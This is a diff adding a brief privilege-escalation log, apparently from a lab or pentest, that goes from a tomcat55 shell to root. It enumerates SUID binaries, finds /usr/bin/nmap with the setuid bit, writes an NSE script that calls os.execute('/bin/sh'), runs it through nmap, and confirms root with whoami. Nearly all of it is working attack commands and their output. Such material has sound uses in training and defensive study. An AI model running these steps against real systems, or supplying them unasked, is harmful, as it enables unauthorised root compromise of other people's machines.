@@ -1,0 +1,26 @@
+Privilege Escalation via SUID Nmap
+
+Initial Access:
+whoami
+tomcat55
+
+id
+uid=110(tomcat55) gid=65534(nogroup) groups=65534(nogroup)
+
+SUID Enumeration:
+find / -perm -4000 2>/dev/null
+
+Interesting Binary Found:
+/usr/bin/nmap
+
+Permission Check:
+ls -l /usr/bin/nmap
+-rwsr-xr-x 1 root root 780676 /usr/bin/nmap
+
+Privilege Escalation Technique:
+echo 'os.execute("/bin/sh")' > /tmp/shell.nse
+nmap --script=/tmp/shell.nse localhost
+
+Verification:
+whoami
+root
